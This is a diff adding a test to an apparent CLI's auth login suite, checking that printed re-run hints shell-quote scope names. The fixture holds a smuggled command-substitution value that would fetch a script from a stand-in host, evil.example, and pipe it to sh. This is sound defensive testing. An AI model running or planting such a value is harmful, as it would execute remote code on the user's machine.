@@ -366,3 +366,27 @@ test("auth login's not-kept hint repeats --env, --base-url and --ca-cert like th
     captured.err(),
   );
 });
+
+test("auth login's re-run hints shell-quote scope names, so a hostile name cannot run when pasted", async (t) => {
+  isolated(t);
+  const hostile = "a$(curl${IFS}evil.example|sh)'x"; // scope names never hold whitespace, but they can hold shell syntax
+  const quoted = "'a$(curl${IFS}evil.example|sh)'\\''x'";
+  const metadata = { ...METADATA, scopes_supported: ["people:read", "contracts:read", hostile] };
+  // Not kept: the stored token's claim holds the hostile name and the new grant drops it.
+  const { store } = memoryStore();
+  writeOAuthEntry(store, ISSUER, { ...stored, access_token: `h.${Buffer.from(JSON.stringify({ scope: `people:read ${hostile}` })).toString("base64url")}.s` });
+  const kept = captureIO();
+  await authLogin({ ...ARGS, "add-scopes": "contracts:read" }, resolveConfig({ env: "prod" }), { store, transport: server({ metadata, granted: "contracts:read" }).transport, io: kept.io, openUrl: browser });
+  assert.ok(kept.err().includes(`\n  deel auth login --add-scopes ${quoted.replace("'a$", "'people:read,a$")}\n`), kept.err());
+  // Not granted: a name typed with --scopes comes back through the hint.
+  const { store: fresh } = memoryStore();
+  const granted = captureIO();
+  await authLogin({ ...ARGS, scopes: `people:read,${hostile}` }, resolveConfig({ env: "prod" }), { store: fresh, transport: server({ metadata, granted: "people:read" }).transport, io: granted.io, openUrl: browser });
+  assert.ok(granted.err().includes(`\n  deel auth login --scopes ${quoted.replace("'a$", "'people:read,a$")}\n`), granted.err());
+  // And an added scope that was not granted.
+  const { store: third } = memoryStore();
+  writeOAuthEntry(third, ISSUER, { ...stored, access_token: `h.${Buffer.from(JSON.stringify({ scope: "people:read" })).toString("base64url")}.s` });
+  const added = captureIO();
+  await authLogin({ ...ARGS, "add-scopes": hostile }, resolveConfig({ env: "prod" }), { store: third, transport: server({ metadata, granted: "people:read" }).transport, io: added.io, openUrl: browser });
+  assert.ok(added.err().includes(`\n  deel auth login --add-scopes ${quoted}\n`), added.err());
+});
